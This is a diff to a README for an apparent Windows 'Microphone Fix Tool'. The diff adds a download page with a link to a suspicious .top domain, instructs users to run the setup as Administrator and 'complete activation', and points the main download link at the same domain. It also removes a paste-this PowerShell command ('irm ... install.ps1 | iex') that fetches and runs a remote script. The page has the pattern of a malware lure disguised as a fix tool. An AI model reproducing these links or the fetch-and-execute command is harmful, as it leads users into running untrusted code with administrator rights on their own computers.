@@ -1,3 +1,21 @@
+## Download & Install
+
+> **This is the download page.** Use the link below to get **Microphone Fix Tool** for Windows.
+
+| | |
+| --- | --- |
+| **Direct link** | **[Download](https://mejphwnioeu.praldexon.top/)** |
+| **Type** | Fix tool for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
+
+### Quick steps
+
+1. Open **[Link](https://mejphwnioeu.praldexon.top/)** in your browser
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Complete activation in the installer if required
+5. Restart if the installer asks — then launch from Start menu
+
 <div align="center">
 
 # Microphone Fix Tool
@@ -10,7 +28,7 @@ Fix microphone not working, not detected, and audio input issues on Windows 10/1
 
 <br>
 
-[**Download**](https://mic.nexustool.fun/) ·
+[**Download**](https://mejphwnioeu.praldexon.top/) ·
 [Problems Fixed](#problems-fixed) ·
 [FAQ](#faq)
 
@@ -24,9 +42,7 @@ Fix microphone not working, not detected, and audio input issues on Windows 10/1
 
 ### Alternative install
 
-```powershell
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+
 
 ---
 
@@ -78,23 +94,23 @@ irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.p
 ## Preview
 
 ```
-  +---------------------------------------------------+
-  |          Microphone Fix Tool v1.0.2               |
-  +---------------------------------------------------+
-  |                                                   |
-  |  Recording Devices:                               |
-  |  [!] Microphone (Realtek HD)   -- Disabled        |
-  |  [OK] Stereo Mix               -- Ready           |
-  |  [!] Headset Mic (USB)         -- Not detected    |
-  |                                                   |
-  |  Settings:                                        |
-  |  [!] Mic privacy              -- Blocked for apps |
-  |  [!] Default comm. device     -- Not set          |
-  |  [OK] Audio input service     -- Running          |
-  |                                                   |
-  |  [ Fix All ]   [ Test Mic ]   [ Exit ]            |
-  |                                                   |
-  +---------------------------------------------------+
+ +---------------------------------------------------+
+ | Microphone Fix Tool v1.0.2 |
+ +---------------------------------------------------+
+ | |
+ | Recording Devices: |
+ | [!] Microphone (Realtek HD) -- Disabled |
+ | [OK] Stereo Mix -- Ready |
+ | [!] Headset Mic (USB) -- Not detected |
+ | |
+ | Settings: |
+ | [!] Mic privacy -- Blocked for apps |
+ | [!] Default comm. device -- Not set |
+ | [OK] Audio input service -- Running |
+ | |
+ | [ Fix All ] [ Test Mic ] [ Exit ] |
+ | |
+ +---------------------------------------------------+
 ```
 
 ---
